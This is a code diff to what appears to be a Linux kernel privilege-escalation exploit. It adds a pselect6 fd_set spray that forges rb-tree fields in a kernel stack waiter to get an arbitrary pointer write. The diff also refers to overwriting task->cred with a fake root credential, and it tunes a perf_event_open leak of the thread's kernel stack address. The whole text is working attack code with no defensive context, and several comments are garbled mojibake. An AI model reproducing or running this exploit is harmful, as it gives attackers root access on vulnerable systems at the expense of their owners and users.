@@ -1598,6 +1598,41 @@ static void stamp_waiter(void)
     /* â2641/2643: G12_STAMP_PS ââ pselect6 ç fd_set æ·è´æ¯æ æ ¡éªçæ è¦çåè¯­
      * ï¼å¬å¼ PoCï¼core_sys_select è¦çæ¬å waiterï¼
      * fs æ nfds å¨æåéï¼åæ¬ RLIMIT_NOFILE å¹¶æ fd å¨æå¼ï¼å¦å EBADF */
+    if (getenv("G12_STAMP_FX3")) {   /* ★A302: **最小覆盖**喷涂 —— 只写 waiter 的 tree 三字段，
+                                      * 保留内核设的 waiter->lock(真锁)/task/prio ⇒ top_waiter 一致性天然成立 */
+        long nfds = 64;                    /* size = 8B/组 ⇒ 6 组共 0x30，只写到 bits+0x30 */
+        size_t szf = (size_t)(((nfds + 63) / 64) * 8);      /* 8 */
+        unsigned char *fs = (unsigned char *)calloc(1, szf * 3);
+        long boff = getenv("G12_BUF_OFF") ? strtol(getenv("G12_BUF_OFF"), NULL, 0) : 0x3cd8;
+        uint64_t bits = (uint64_t)g_stack_base + (uint64_t)boff;
+        uint64_t target = 0, child = 0;
+        int k;
+        if (!fs || !g_task) { free(fs); return; }
+        if (getenv("G12_FX1_TASKREL")) target = (uint64_t)g_task + (uint64_t)strtoull(getenv("G12_FX1_TASKREL"), NULL, 0);
+        else if (getenv("G12_FX1_TARGET_REL")) target = g_text + (uint64_t)strtoull(getenv("G12_FX1_TARGET_REL"), NULL, 0);
+        else if (getenv("G12_FX1_TARGET")) target = (uint64_t)strtoull(getenv("G12_FX1_TARGET"), NULL, 0);
+        if (!target) { free(fs); return; }
+        if (getenv("G12_FX3_CHILD")) child = (uint64_t)strtoull(getenv("G12_FX3_CHILD"), NULL, 0);
+        /* 组布局：in@fs+0 / out@fs+0x08 / exp@fs+0x10 ⇒ bits+0x08 = out[0], bits+0x10 = exp[0] */
+        *(uint64_t *)(fs + 0x08) = (target - 8ULL) | 1ULL;   /* __rb_parent_color：parent=target-8, RED */
+        *(uint64_t *)(fs + 0x10) = child;                    /* rb_right（0 ⇒ NULL 写；非 0 ⇒ 写该指针） */
+        /* bits+0x18(rb_left) = res_in = in 位图 & ready；in 全 0 ⇒ rb_left = 0 ✓
+         * bits+0x20/0x28 = res_out/res_ex，同样为 0 ✓（只碰 pi_tree 前半，pi 不参与本次链路）
+         * bits+0x38(task)/0x40(lock)/0x48(prio) **保持内核原值** ⇒ 一致性成立 */
+        { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
+        for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY | O_WRONLY) < 0) break;
+        errno = 0;
+        { int _rep = getenv("G12_SPRAY_REP") ? atoi(getenv("G12_SPRAY_REP")) : 3; int _k;
+          for (_k = 0; _k < _rep; _k++) {
+              struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
+              long r = syscall(SYS_pselect6, (int)nfds, fs, fs + szf, fs + 2 * szf, &tv0, (void *)0);
+              g_stamp_ret = (r < 0) ? -errno : (int)r; g_stamp_errno = errno;
+          } }
+        g_fx2_bits = bits; g_fx2_cred = child;
+        g_w_stamped = 1; __sync_synchronize();
+        free(fs);
+        return;
+    }
     if (getenv("G12_STAMP_FX2")) {   /* ★A293: 指针写 task->cred = fake cred（uid@+4=0，CONFIG_USER_NS 关闭 ⇒ 不需要 user_ns） */
         long nfds = 320;
         size_t szf = (size_t)(((nfds + 63) / 64) * 8);
@@ -1675,9 +1710,12 @@ static void stamp_waiter(void)
         *(uint64_t *)(fs + 0x70) = 0;                  /* ★owner = 0 ⇒ 链在 [9] 干净退出 */
         for (k = 0; k < (int)nfds; k++) if (open("/dev/null", O_RDONLY) < 0) break;
         errno = 0;
-        { struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
-          long r = syscall(SYS_pselect6, (int)nfds, fs, fs + szf, fs + 2 * szf, &tv0, (void *)0);
-          g_stamp_ret = (r < 0) ? -errno : (int)r; g_stamp_errno = errno; }
+        { int _rep = getenv("G12_SPRAY_REP") ? atoi(getenv("G12_SPRAY_REP")) : 3; int _k;
+          for (_k = 0; _k < _rep; _k++) {
+              struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
+              long r = syscall(SYS_pselect6, (int)nfds, fs, fs + szf, fs + 2 * szf, &tv0, (void *)0);
+              g_stamp_ret = (r < 0) ? -errno : (int)r; g_stamp_errno = errno;
+          } }
         if (getenv("G12_STAMP_MARK")) {   /* ★A283: 默认关闭 —— 喷涂后任何 mark() 都会冲掉喷涂区（A259） */
             char _b[112]; snprintf(_b, sizeof _b, "fx1 bits=%llx waiter=%llx lk=%llx tgt=%llx r=%d e=%d",
                   (unsigned long long)bits, (unsigned long long)waiter, (unsigned long long)lk,
@@ -2314,13 +2352,14 @@ static void leak_own_stack(void)
     pe.sample_type = PERF_SAMPLE_IP | PERF_SAMPLE_REGS_INTR;
     pe.sample_regs_intr = (1ULL << 31) | (1ULL << 32);   /* SP, PC */
     pe.disabled = 1; pe.exclude_kernel = 0; pe.wakeup_events = 1;
-    fd = (int)syscall(SYS_perf_event_open, &pe, 0, -1, -1, 0);
+    fd = (int)syscall(SYS_perf_event_open, &pe, (pid_t)tid_of(), -1, -1, 0);   /* ★A301: 只采 W 自己（pid=0 会混入 main 的栈）*/
     if (fd < 0) { printf("[!] perf_event_open errno=%d\n", errno); return; }
     mp = mmap(NULL, dsz + pg, PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
     if (mp == MAP_FAILED) { printf("[!] perf mmap errno=%d\n", errno); close(fd); return; }
     ioctl(fd, PERF_EVENT_IOC_RESET, 0);
     ioctl(fd, PERF_EVENT_IOC_ENABLE, 0);
-    for (i = 0; i < 4000; i++) syscall(SYS_getpid);
+    { int _ni = getenv("G12_LEAK_N") ? atoi(getenv("G12_LEAK_N")) : 12000;
+      for (i = 0; i < _ni; i++) syscall(SYS_getpid); }
     ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
     head = mp->data_head; tail = mp->data_tail; data = (unsigned char *)mp + pg;
     while (tail < head) {
@@ -2341,7 +2380,8 @@ static void leak_own_stack(void)
     }
     mp->data_tail = tail;
     close(fd);
-    if (!best || bestc < 3) { printf("[!] W stack leak failed (best=%#lx votes=%d)\n", best, bestc); return; }
+    { int _minv = getenv("G12_LEAK_MIN") ? atoi(getenv("G12_LEAK_MIN")) : 8;
+      if (!best || bestc < _minv) { printf("[!] W stack leak failed (best=%#lx votes=%d min=%d)\n", best, bestc, _minv); return; } }
     g_stack_base = best; g_e_est = best + 0x3c38;
     printf("[+] W stack: base=%#lx votes=%d waiter=%#lx\n", best, bestc, g_e_est);
     fflush(stdout);
